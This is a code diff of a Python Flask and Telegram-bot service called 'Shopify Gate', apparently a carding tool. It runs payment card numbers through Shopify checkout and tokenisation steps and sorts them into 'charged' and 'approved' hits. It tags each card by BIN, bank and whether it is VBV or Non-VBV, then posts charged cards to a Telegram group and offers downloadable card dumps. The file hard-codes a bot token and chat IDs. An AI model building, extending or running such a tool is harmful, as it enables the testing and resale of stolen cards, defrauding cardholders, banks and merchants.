@@ -1,10 +1,11 @@
 #!/usr/bin/env python3
 """
-Shopify Gate v3.5 — MASTER/SLAVE multi-host sync.
-Master: bot poll + registry + dumps. Slave: bot off, groups master se pull,
-hits master ko report. MULTI-GC (2 default) + per-GC ON/OFF toggle (owner only),
-GC add/remove from Telegram, CHARGED-ONLY push with BIN + bank + VBV tag.
-Admin bot buttons: [Mix dump] [Charged-only dump] [Stats] [Status] [Groups]
+Shopify Gate v4.0 — SINGLE GC, no group management.
+One global push ON/OFF toggle (owner only), CHARGED-ONLY push with BIN + bank +
+VBV/Non-VBV, admin dump buttons, premium emojis.
+Lean flow: discovery -> checkout init -> 2 proposals -> PCI (4 vaults) -> submit
+(renegotiation+retries) -> poll verdict.
+Admin bot buttons: [Mix dump] [Charged-only dump] [Stats] [Status] [Panel]
 """
 
 import base64
@@ -27,23 +28,12 @@ app = Flask(__name__)
 PORT = int(os.environ.get("PORT", "8090"))
 
 # ────────────────────────────────────────────────────────────
-# TELEGRAM CONFIG
+# TELEGRAM CONFIG — SINGLE GC ONLY
 # ────────────────────────────────────────────────────────────
 TELEGRAM_BOT_TOKEN = os.environ.get("TELEGRAM_BOT_TOKEN", "9075648807:AAHhJ8WWJdsj1qLeZCaLaaqBrErFwMVARH8")
-TELEGRAM_CHAT_ID   = os.environ.get("TELEGRAM_CHAT_ID", "-1003891414952")   # GC #1
-TELEGRAM_CHAT_ID_2 = os.environ.get("TELEGRAM_CHAT_ID_2", "-1005870644510") # GC #2 — edit or /addgc /delgc
+TELEGRAM_CHAT_ID   = os.environ.get("TELEGRAM_CHAT_ID", "-1003891414952")
 ADMIN_CHAT_ID      = os.environ.get("ADMIN_CHAT_ID", "7335579195")
-
-# ────────────────────────────────────────────────────────────
-# MULTI-HOST SYNC
-#   MASTER (MASTER_URL khaali): bot poll ON, registry authoritative
-#   SLAVE  (MASTER_URL set)   : bot poll OFF, groups master se pull, hits master ko POST
-# ────────────────────────────────────────────────────────────
-MASTER_URL   = os.environ.get("MASTER_URL", "").strip().rstrip("/")
-SYNC_SECRET  = os.environ.get("SYNC_SECRET", "onyx-sync-change-me")
-SYNC_INTERVAL = max(3, int(os.environ.get("SYNC_INTERVAL", "8")))
-IS_SLAVE     = bool(MASTER_URL)
-BOT_ENABLED  = os.environ.get("BOT_ENABLED", "1") not in ("0", "false", "False", "no") and not IS_SLAVE
+BOT_ENABLED        = os.environ.get("BOT_ENABLED", "1") not in ("0", "false", "False", "no")
 
 START_TIME = time.time()
 _last_update_id = [0]
@@ -93,178 +83,54 @@ EMOJI = {
 }
 
 # ────────────────────────────────────────────────────────────
-# GROUP REGISTRY — multi-GC, per-GC ON/OFF, persisted
+# GLOBAL PUSH STATE — persisted, owner toggled
 # ────────────────────────────────────────────────────────────
-GROUPS_FILE = os.environ.get(
-    "GROUPS_FILE",
-    os.path.join(os.path.dirname(os.path.abspath(__file__)), "groups.json"),
+STATE_FILE = os.environ.get(
+    "STATE_FILE",
+    os.path.join(os.path.dirname(os.path.abspath(__file__)), "push_state.json"),
 )
-_GROUPS = []
-_GROUPS_LOCK = threading.RLock()
+_PUSH_ON = [True]
+_STATE_LOCK = threading.RLock()
 
 
-def _groups_seed():
-    ids = [x.strip() for x in os.environ.get("TELEGRAM_CHAT_IDS", "").split(",") if x.strip()]
-    if not ids:
-        if TELEGRAM_CHAT_ID:
-            ids.append(str(TELEGRAM_CHAT_ID))
-        if TELEGRAM_CHAT_ID_2:
-            ids.append(str(TELEGRAM_CHAT_ID_2))
-    out = []
-    for i, gid in enumerate(dict.fromkeys(ids), start=1):
-        out.append({"chat_id": str(gid), "title": f"Group {i}", "enabled": True})
-    return out
-
-
-def _groups_save():
-    with _GROUPS_LOCK:
+def _state_load():
+    with _STATE_LOCK:
         try:
-            with open(GROUPS_FILE, "w") as f:
-                json.dump(_GROUPS, f, indent=2)
-        except Exception as e:
-            print(f"[groups] save fail: {e}", flush=True)
-
-
-def _groups_load():
-    global _GROUPS
-    with _GROUPS_LOCK:
-        loaded = None
-        try:
-            with open(GROUPS_FILE) as f:
-                data = json.load(f)
-            if isinstance(data, list):
-                loaded = [g for g in data if isinstance(g, dict) and g.get("chat_id")]
+            with open(STATE_FILE) as f:
+                d = json.load(f)
+            _PUSH_ON[0] = bool(d.get("enabled", True))
         except Exception:
-            loaded = None
-        _GROUPS = loaded if loaded is not None else _groups_seed()
-        for g in _GROUPS:
-            g["chat_id"] = str(g["chat_id"])
-            g.setdefault("title", g["chat_id"])
-            g["enabled"] = bool(g.get("enabled", True))
-        _groups_save()
+            _PUSH_ON[0] = True
+        _state_save()
 
 
-def _groups_replace(items):
-    clean = []
-    for g in items or []:
-        if not isinstance(g, dict) or not g.get("chat_id"):
-            continue
-        cid = str(g["chat_id"])
-        clean.append({"chat_id": cid, "title": g.get("title") or cid, "enabled": bool(g.get("enabled", True))})
-    with _GROUPS_LOCK:
-        _GROUPS[:] = clean
-    _groups_save()
+def _state_save():
+    with _STATE_LOCK:
+        try:
+            with open(STATE_FILE, "w") as f:
+                json.dump({"enabled": _PUSH_ON[0]}, f)
+        except Exception as e:
+            print(f"[state] save fail: {e}", flush=True)
 
 
-def _groups_all():
-    with _GROUPS_LOCK:
-        return [dict(g) for g in _GROUPS]
+def _push_on():
+    with _STATE_LOCK:
+        return _PUSH_ON[0]
 
 
-def _groups_enabled():
-    with _GROUPS_LOCK:
-        return [g["chat_id"] for g in _GROUPS if g.get("enabled")]
+def _push_toggle():
+    with _STATE_LOCK:
+        _PUSH_ON[0] = not _PUSH_ON[0]
+        state = _PUSH_ON[0]
+    _state_save()
+    return state
 
 
-def _group_get(chat_id):
-    cid = str(chat_id)
-    with _GROUPS_LOCK:
-        for g in _GROUPS:
-            if g["chat_id"] == cid:
-                return dict(g)
-    return None
-
-
-def _group_title(chat_id):
-    g = _group_get(chat_id)
-    return (g.get("title") if g else "") or str(chat_id)
-
-
-def _tg_get_chat_title(chat_id):
-    try:
-        url = f"https://api.telegram.org/bot{TELEGRAM_BOT_TOKEN}/getChat?chat_id={chat_id}"
-        with urllib.request.urlopen(urllib.request.Request(url), timeout=8) as r:
-            d = json.loads(r.read().decode())
-        if d.get("ok"):
-            res = d.get("result", {})
-            return res.get("title") or (res.get("username") and "@" + res["username"]) or ""
-    except Exception:
-        pass
-    return ""
-
-
-def _group_add(chat_id, title=""):
-    cid = str(chat_id).strip()
-    if not cid:
-        return False
-    with _GROUPS_LOCK:
-        for g in _GROUPS:
-            if g["chat_id"] == cid:
-                if title:
-                    g["title"] = title
-                return False
-        _GROUPS.append({"chat_id": cid, "title": title or cid, "enabled": True})
-    _groups_save()
-    return True
-
-
-def _group_del(chat_id):
-    cid = str(chat_id).strip()
-    with _GROUPS_LOCK:
-        before = len(_GROUPS)
-        _GROUPS[:] = [g for g in _GROUPS if g["chat_id"] != cid]
-        changed = len(_GROUPS) != before
-    if changed:
-        _groups_save()
-    return changed
-
-
-def _group_toggle(chat_id):
-    cid = str(chat_id).strip()
-    with _GROUPS_LOCK:
-        for g in _GROUPS:
-            if g["chat_id"] == cid:
-                g["enabled"] = not g.get("enabled", True)
-                state = g["enabled"]
-                _groups_save()
-                return state
-    return None
-
-
-# ────────────────────────────────────────────────────────────
-# SYNC WORKERS
-# ────────────────────────────────────────────────────────────
-def _sync_pull_once():
-    if not IS_SLAVE:
-        return False
-    try:
-        url = f"{MASTER_URL}/sync/groups?secret={urllib.parse.quote(SYNC_SECRET)}"
-        with urllib.request.urlopen(urllib.request.Request(url), timeout=6) as r:
-            d = json.loads(r.read().decode())
-        if d.get("ok"):
-            _groups_replace(d.get("groups") or [])
-            return True
-    except Exception as e:
-        print(f"[sync] pull fail: {e}", flush=True)
-    return False
-
-
-def _sync_loop():
-    time.sleep(1.5)
-    while True:
-        _sync_pull_once()
-        time.sleep(SYNC_INTERVAL)
-
-
-def _sync_report_hit(kind, card_str):
-    if not IS_SLAVE:
-        return
-    try:
-        data = urllib.parse.urlencode({"secret": SYNC_SECRET, "type": kind, "card": card_str}).encode()
-        req = urllib.request.Request(f"{MASTER_URL}/sync/hit", data=data, method="POST")
-        urllib.request.urlopen(req, timeout=6).read()
-    except Exception as e:
-        print(f"[sync] hit report fail: {e}", flush=True)
+def _push_set(val):
+    with _STATE_LOCK:
+        _PUSH_ON[0] = bool(val)
+    _state_save()
+    return _PUSH_ON[0]
 
 
 # ────────────────────────────────────────────────────────────
@@ -277,7 +143,6 @@ _HIT_LOCK = threading.Lock()
 def _store_hit(kind, card_str):
     with _HIT_LOCK:
         _HIT_LOG.append({"type": kind, "card": card_str, "ts": time.time()})
-    _sync_report_hit(kind, card_str)
 
 
 def _generate_dump(kind):
@@ -297,7 +162,6 @@ BIN_ONLINE = os.environ.get("BIN_ONLINE", "1") not in ("0", "false", "False", "n
 _BIN_CACHE = {}
 _BIN_LOCK = threading.Lock()
 
-# 6 or 8 digit prefixes -> bank / country / vbv tag
 BIN_DB = {
     # ── India (VBV enforced) ────────────────────────────────
     "400000": {"bank": "HDFC BANK", "country": "IN", "vbv": "VBV"},
@@ -469,12 +333,6 @@ def _bin_lookup(number):
                 info["vbv"] = "VBV"
             elif c in NONVBV_COUNTRIES:
                 info["vbv"] = "NON-VBV"
-        else:
-            c = info["country"]
-            if c in VBV_COUNTRIES:
-                info["vbv"] = "VBV"
-            elif c in NONVBV_COUNTRIES:
-                info["vbv"] = "NON-VBV"
 
     if not info["bank"]:
         info["bank"] = "UNKNOWN BANK"
@@ -610,44 +468,42 @@ def _tg_getme():
 
 
 # ────────────────────────────────────────────────────────────
-# GROUP TOGGLE PANELS / KEYBOARDS
+# TOGGLE PANEL / KEYBOARDS
 # ────────────────────────────────────────────────────────────
-def _toggle_button(chat_id):
-    g = _group_get(chat_id)
-    on = bool(g and g.get("enabled"))
+def _toggle_button():
+    on = _push_on()
     return {"text": "🟢 Push ON — tap to turn OFF" if on else "🔴 Push OFF — tap to turn ON",
-            "callback_data": f"gpanel|{chat_id}"}
+            "callback_data": "ptog"}
 
 
-def _hit_toggle_markup(chat_id):
-    g = _group_get(chat_id)
-    on = bool(g and g.get("enabled"))
+def _hit_toggle_markup():
+    on = _push_on()
     return {"inline_keyboard": [[{
         "text": "🟢 Push ON" if on else "🔴 Push OFF",
-        "callback_data": f"gtog|{chat_id}",
+        "callback_data": "ptog",
     }]]}
 
 
-def _panel_text(chat_id):
-    g = _group_get(chat_id)
-    on = bool(g and g.get("enabled"))
-    title = htmllib.escape(_group_title(chat_id))
+def _panel_text():
+    on = _push_on()
     return (
         f"{EMOJI['crown']} <b>PUSH CONTROL</b> {EMOJI['bell']}\n"
-        f"{EMOJI['arrow']} {EMOJI['house']} <b>GC:</b> {title}\n"
-        f"{EMOJI['arrow']} {EMOJI['bookmark']} <b>ID:</b> <code>{chat_id}</code>\n"
+        f"{EMOJI['arrow']} {EMOJI['house']} <b>GC:</b> <code>{TELEGRAM_CHAT_ID}</code>\n"
         f"{EMOJI['arrow']} {EMOJI['battery']} <b>Status:</b> {'🟢 ON — hits will land here' if on else '🔴 OFF — muted'}\n\n"
         f"{EMOJI['speech']} Owner only. Tap button to toggle."
     )
 
 
-def _send_panel(chat_id):
-    return _tg_send_raw(chat_id, _panel_text(chat_id),
-                        reply_markup={"inline_keyboard": [[_toggle_button(chat_id)]]})
+def _panel_markup():
+    return {"inline_keyboard": [[_toggle_button()]]}
+
+
+def _send_panel(chat_id=None):
+    return _tg_send_raw(chat_id or TELEGRAM_CHAT_ID, _panel_text(), reply_markup=_panel_markup())
 
 
 # ────────────────────────────────────────────────────────────
-# HIT PUSH — CHARGED ONLY → ALL ENABLED GCs. Admin DM: SILENT.
+# HIT PUSH — CHARGED ONLY → SINGLE GC. Admin DM: SILENT.
 # ────────────────────────────────────────────────────────────
 def _tg_push_hit(card, currency, result, variant, proxy_status, shop_url):
     try:
@@ -669,8 +525,7 @@ def _tg_push_hit(card, currency, result, variant, proxy_status, shop_url):
         if kind != "charged":
             return
 
-        targets = _groups_enabled()
-        if not targets:
+        if not _push_on() or not TELEGRAM_CHAT_ID:
             return
 
         site_clean = (shop_url or "").replace("https://", "").replace("http://", "").rstrip("/") or "unknown"
@@ -696,8 +551,7 @@ def _tg_push_hit(card, currency, result, variant, proxy_status, shop_url):
         if result.get("order_id"):
             msg += f"\n{EMOJI['arrow']} {EMOJI['trophy']} <b>Order ID:</b> <code>{result['order_id']}</code>"
 
-        for cid in targets:
-            _tg_send_raw(cid, msg, reply_markup=_hit_toggle_markup(cid))
+        _tg_send_raw(TELEGRAM_CHAT_ID, msg, reply_markup=_hit_toggle_markup())
     except Exception as e:
         print(f"[tg] push fail: {e}", flush=True)
 
@@ -717,32 +571,10 @@ def _admin_keyboard():
                 {"text": "🆗 Refresh Status", "callback_data": "status"},
             ],
             [
-                {"text": "🗂 Groups — manage ON/OFF", "callback_data": "gcpanel"},
+                {"text": "🔔 Push Panel", "callback_data": "panel"},
             ],
         ]
     }
-
-
-def _groups_panel():
-    gs = _groups_all()
-    if not gs:
-        return f"{EMOJI['no']} Koi GC nahi juda. /addgc se add karo.", {"inline_keyboard": []}
-    rows = []
-    for g in gs:
-        dot = "🟢" if g.get("enabled") else "🔴"
-        rows.append([
-            {"text": f"{dot} {g.get('title', g['chat_id'])[:28]}", "callback_data": f"gpanel|{g['chat_id']}"},
-            {"text": "🗑", "callback_data": f"gdel|{g['chat_id']}"},
-        ])
-    rows.append([{"text": "➕ Add GC (/addgc)", "callback_data": "gcadd_help"}])
-    text = (
-        f"{EMOJI['folder']} <b>GROUP REGISTRY</b> {EMOJI['gem']}\n"
-        f"{EMOJI['arrow']} Total: <b>{len(gs)}</b> | "
-        f"ON: <b>{sum(1 for g in gs if g.get('enabled'))}</b>\n"
-        f"{EMOJI['arrow']} Role: <b>{'SLAVE' if IS_SLAVE else 'MASTER'}</b>\n\n"
-        f"{EMOJI['speech']} Dot pe tap = ON/OFF toggle. 🗑 = remove."
-    )
-    return text, {"inline_keyboard": rows}
 
 
 # ────────────────────────────────────────────────────────────
@@ -765,19 +597,18 @@ def _handle_bot_command(cmd, chat_id, from_id, chat_type="private", msg=None):
         with _HIT_LOCK:
             n_c = sum(1 for h in _HIT_LOG if h["type"] == "charged")
             n_a = sum(1 for h in _HIT_LOG if h["type"] == "approved")
-        gs = _groups_all()
         msg_out = (
             f"{EMOJI['crown']} <b>Onyx Gate — Admin Panel</b> {EMOJI['gem']}\n"
             f"{EMOJI['arrow']} {EMOJI['ok']} <b>State:</b> ONLINE\n"
-            f"{EMOJI['arrow']} {EMOJI['link']} <b>Role:</b> {'SLAVE' if IS_SLAVE else 'MASTER'}\n"
+            f"{EMOJI['arrow']} {EMOJI['house']} <b>GC:</b> <code>{TELEGRAM_CHAT_ID}</code>\n"
+            f"{EMOJI['arrow']} {EMOJI['battery']} <b>Push:</b> {'🟢 ON' if _push_on() else '🔴 OFF'}\n"
             f"{EMOJI['arrow']} {EMOJI['hourglass']} <b>Uptime:</b> {hrs}h {mins}m {secs}s\n"
             f"{EMOJI['arrow']} {EMOJI['dino']} <b>Bot:</b> @{api_info}\n"
             f"{EMOJI['arrow']} {EMOJI['speaker']} <b>TG API:</b> {'✅ OK' if api_ok else '❌ FAIL — ' + api_info}\n"
             f"{EMOJI['arrow']} {EMOJI['dollar']} <b>Charged hits:</b> {n_c}\n"
             f"{EMOJI['arrow']} {EMOJI['star']} <b>Approved hits:</b> {n_a}\n"
-            f"{EMOJI['arrow']} {EMOJI['folder']} <b>GCs:</b> {len(gs)} total / {sum(1 for g in gs if g.get('enabled'))} ON\n"
             f"{EMOJI['arrow']} {EMOJI['bell']} <b>Time:</b> {datetime.now().strftime('%Y-%m-%d %H:%M:%S')}\n\n"
-            f"{EMOJI['news']} Tap buttons below to download dumps / manage GCs."
+            f"{EMOJI['news']} Tap buttons below for dumps / panel."
         )
         _tg_send_raw(chat_id, msg_out, reply_markup=_admin_keyboard())
 
@@ -801,95 +632,29 @@ def _handle_bot_command(cmd, chat_id, from_id, chat_type="private", msg=None):
             f"{EMOJI['arrow']} <b>Type:</b> <b>{vbv_tag}</b>"
         ))
 
+    elif cmd == "/panel":
+        _send_panel(chat_id)
+        if str(chat_id) != str(TELEGRAM_CHAT_ID):
+            _send_panel(TELEGRAM_CHAT_ID)
+
+    elif cmd in ("/on", "/off"):
+        state = _push_set(cmd == "/on")
+        _tg_send_raw(chat_id, f"{'🟢 Push ON' if state else '🔴 Push OFF'} — GC me apply.")
+
     elif cmd == "/help":
         _tg_send_raw(chat_id, (
             f"{EMOJI['crown']} <b>Admin Commands</b> {EMOJI['gem']}\n"
             f"{EMOJI['arrow']} /status — bot online status\n"
             f"{EMOJI['arrow']} /test — test notification\n"
             f"{EMOJI['arrow']} /bin [bin] — BIN → bank / country / VBV\n"
-            f"{EMOJI['arrow']} /gc — group list + ON/OFF\n"
-            f"{EMOJI['arrow']} /addgc [id] — GC add (group me bina id bhejo = wahi GC)\n"
-            f"{EMOJI['arrow']} /delgc [id] — GC remove\n"
-            f"{EMOJI['arrow']} /on [id] — push ON\n"
-            f"{EMOJI['arrow']} /off [id] — push OFF\n"
-            f"{EMOJI['arrow']} /pushpanel — sab GC me toggle panel bhejo\n"
+            f"{EMOJI['arrow']} /panel — GC me ON/OFF panel bhejo\n"
+            f"{EMOJI['arrow']} /on — push ON\n"
+            f"{EMOJI['arrow']} /off — push OFF\n"
             f"{EMOJI['arrow']} /help — this message\n\n"
             f"{EMOJI['news']} <b>Dump buttons:</b>\n"
             f"{EMOJI['fire']} <b>Mix</b> → charged + approved → <code>normaldazzxelerxdump.txt</code>\n"
             f"{EMOJI['gem']} <b>Charged</b> → charged only → <code>uhqdazzelerxdump.txt</code>"
         ), reply_markup=_admin_keyboard())
-
-    elif cmd == "/gc":
-        text, kb = _groups_panel()
-        _tg_send_raw(chat_id, text, reply_markup=kb)
-
-    elif cmd == "/addgc":
-        target = ""
-        if args:
-            target = args[0]
-        elif chat_type in ("group", "supergroup"):
-            target = str(chat_id)
-        else:
-            rt = msg.get("reply_to_message") or {}
-            fwd = rt.get("forward_from_chat") or {}
-            target = str(fwd.get("id") or "")
-            if not target:
-                origin = rt.get("forward_origin") or {}
-                target = str((origin.get("chat") or {}).get("id") or "")
-        if not target:
-            _tg_send_raw(chat_id, f"{EMOJI['no']} ID do: <code>/addgc -1001234567890</code>\n"
-                                  f"{EMOJI['speech']} Ya GC ke andar bina id /addgc bhejo.")
-            return
-        target = target.strip()
-        if target.startswith("@"):
-            pass
-        elif re.match(r"^-?\d+$", target):
-            pass
-        else:
-            m = re.search(r"(?:t\.me/|telegram\.me/)([A-Za-z0-9_]+)", target)
-            if m:
-                target = "@" + m.group(1)
-        if _group_add(target, _tg_get_chat_title(target)):
-            _tg_send_raw(chat_id, f"{EMOJI['ok']} <b>GC added:</b> <code>{target}</code> — push ON.\n"
-                                  f"{EMOJI['speech']} Panel bhej raha hoon…")
-            _send_panel(target)
-        else:
-            _tg_send_raw(chat_id, f"{EMOJI['bell']} Already in list: <code>{target}</code>")
-
-    elif cmd == "/delgc":
-        target = args[0] if args else (str(chat_id) if chat_type in ("group", "supergroup") else "")
-        if not target:
-            _tg_send_raw(chat_id, f"{EMOJI['no']} ID do ya GC me /delgc bhejo.")
-            return
-        if _group_del(target):
-            _tg_send_raw(chat_id, f"{EMOJI['trash']} Removed: <code>{target}</code>")
-        else:
-            _tg_send_raw(chat_id, f"{EMOJI['no']} Not found: <code>{target}</code>")
-
-    elif cmd in ("/on", "/off"):
-        target = args[0] if args else (str(chat_id) if chat_type in ("group", "supergroup") else "")
-        if not target:
-            _tg_send_raw(chat_id, f"{EMOJI['no']} ID do ya GC me bhejo.")
-            return
-        g = _group_get(target)
-        if not g:
-            _tg_send_raw(chat_id, f"{EMOJI['no']} Not found: <code>{target}</code>")
-            return
-        want = cmd == "/on"
-        if bool(g.get("enabled")) != want:
-            _group_toggle(target)
-        _tg_send_raw(chat_id, f"{'🟢 ON' if want else '🔴 OFF'} → <code>{target}</code>")
-
-    elif cmd == "/pushpanel":
-        gs = _groups_all()
-        if not gs:
-            _tg_send_raw(chat_id, f"{EMOJI['no']} Koi GC nahi juda.")
-            return
-        ok = 0
-        for g in gs:
-            if _send_panel(g["chat_id"]):
-                ok += 1
-        _tg_send_raw(chat_id, f"{EMOJI['ok']} Panel sent to {ok}/{len(gs)} GCs.")
 
     else:
         _tg_send_raw(chat_id, f"{EMOJI['no']} Unknown command: <code>{cmd}</code>\n{EMOJI['speech']} Try /help")
@@ -903,21 +668,22 @@ def _handle_callback(cb):
     message_id = m.get("message_id", 0)
     data = cb.get("data", "")
 
-    if data.startswith("gpanel|") or data.startswith("gtog|"):
+    if data in ("ptog", "panel"):
         if str(from_id) != str(ADMIN_CHAT_ID):
             _tg_answer_callback(cb_id, "⛔ Owner only", alert=True)
             return
-        mode, _, gid = data.partition("|")
-        state = _group_toggle(gid)
-        if state is None:
-            _tg_answer_callback(cb_id, "❓ GC list me nahi", alert=True)
+        if data == "panel":
+            _tg_answer_callback(cb_id, "🔔 Panel")
+            _send_panel(chat_id)
+            if str(chat_id) != str(TELEGRAM_CHAT_ID):
+                _send_panel(TELEGRAM_CHAT_ID)
             return
+        state = _push_toggle()
         _tg_answer_callback(cb_id, "🟢 Push ON" if state else "🔴 Push OFF")
-        if mode == "gpanel":
-            _tg_edit_text(chat_id, message_id, _panel_text(gid),
-                          reply_markup={"inline_keyboard": [[_toggle_button(gid)]]})
+        if "PUSH CONTROL" in (m.get("text") or ""):
+            _tg_edit_text(chat_id, message_id, _panel_text(), reply_markup=_panel_markup())
         else:
-            _tg_edit_markup(chat_id, message_id, _hit_toggle_markup(gid))
+            _tg_edit_markup(chat_id, message_id, _hit_toggle_markup())
         return
 
     if str(from_id) != str(ADMIN_CHAT_ID):
@@ -953,31 +719,6 @@ def _handle_callback(cb):
     elif data == "status":
         _tg_answer_callback(cb_id, "🔄 Refreshing…")
         _handle_bot_command("/status", chat_id, from_id)
-
-    elif data == "gcpanel":
-        _tg_answer_callback(cb_id, "🗂 Groups")
-        text, kb = _groups_panel()
-        _tg_send_raw(chat_id, text, reply_markup=kb)
-
-    elif data.startswith("gdel|"):
-        gid = data.split("|", 1)[1]
-        if _group_del(gid):
-            _tg_answer_callback(cb_id, "🗑 Removed")
-        else:
-            _tg_answer_callback(cb_id, "❓ Not found")
-        text, kb = _groups_panel()
-        _tg_edit_text(chat_id, message_id, text, reply_markup=kb)
-
-    elif data == "gcadd_help":
-        _tg_answer_callback(cb_id, "➕ /addgc")
-        _tg_send_raw(chat_id, (
-            f"{EMOJI['plus']} <b>GC add kaise kare</b>\n"
-            f"{EMOJI['arrow']} 1) Bot ko GC me add karo (admin banao)\n"
-            f"{EMOJI['arrow']} 2) Us GC me <code>/addgc</code> bhejo — wahi GC jud jayega\n"
-            f"{EMOJI['arrow']} 3) Ya DM me <code>/addgc -1001234567890</code>\n"
-            f"{EMOJI['arrow']} 4) Ya kisi forwarded GC message pe reply karke <code>/addgc</code>\n\n"
-            f"{EMOJI['speech']} Har GC ka apna ON/OFF button hota hai."
-        ))
 
     else:
         _tg_answer_callback(cb_id, "❓ Unknown")
@@ -3001,43 +2742,23 @@ def shopii_graphql():
                         "Price": "0.00", "Proxy": "not used", "Response": "ERROR", "Status": "false"}), 200
 
 
-# ────────────────────────────────────────────────────────────
-# SYNC ENDPOINTS
-# ────────────────────────────────────────────────────────────
-@app.route("/sync/groups", methods=["GET"])
-def sync_groups():
-    if request.args.get("secret") != SYNC_SECRET:
-        return jsonify({"ok": False, "error": "bad secret"}), 403
-    return jsonify({"ok": True, "role": "SLAVE" if IS_SLAVE else "MASTER", "groups": _groups_all()})
-
-
-@app.route("/sync/hit", methods=["POST"])
-def sync_hit():
-    if request.values.get("secret") != SYNC_SECRET:
-        return jsonify({"ok": False, "error": "bad secret"}), 403
-    kind = request.values.get("type", "charged")
-    card = request.values.get("card", "").strip()
-    if card:
-        with _HIT_LOCK:
-            _HIT_LOG.append({"type": kind, "card": card, "ts": time.time()})
-    return jsonify({"ok": True, "stored": bool(card)})
-
-
 @app.route("/shopii/health", methods=["GET"])
 def health():
     api_ok, api_info = _tg_getme()
-    gs = _groups_all()
+    with _HIT_LOCK:
+        n_c = sum(1 for h in _HIT_LOG if h["type"] == "charged")
+        n_a = sum(1 for h in _HIT_LOG if h["type"] == "approved")
     return jsonify({
         "status": "ok",
         "service": "shopify-gate",
-        "role": "SLAVE" if IS_SLAVE else "MASTER",
-        "master_url": MASTER_URL or None,
+        "chat_id": TELEGRAM_CHAT_ID,
+        "push_enabled": _push_on(),
         "bot_enabled": BOT_ENABLED,
         "bot_api": "ok" if api_ok else "fail",
         "bot_username": api_info,
         "uptime_sec": int(time.time() - START_TIME),
-        "groups_total": len(gs),
-        "groups_enabled": sum(1 for g in gs if g.get("enabled")),
+        "charged_hits": n_c,
+        "approved_hits": n_a,
         "bin_online": BIN_ONLINE,
         "admin_id": ADMIN_CHAT_ID,
     })
@@ -3050,15 +2771,12 @@ def _handle_all(e):
                     "Response": "ERROR", "Status": "false"}), 200
 
 
-_groups_load()
+_state_load()
 
 if BOT_ENABLED:
     threading.Thread(target=_bot_poll_loop, daemon=True).start()
 else:
-    print("[bot] poll disabled on this instance (slave)", flush=True)
-
-if IS_SLAVE:
-    threading.Thread(target=_sync_loop, daemon=True).start()
+    print("[bot] poll disabled (BOT_ENABLED=0)", flush=True)
 
 
 if __name__ == "__main__":
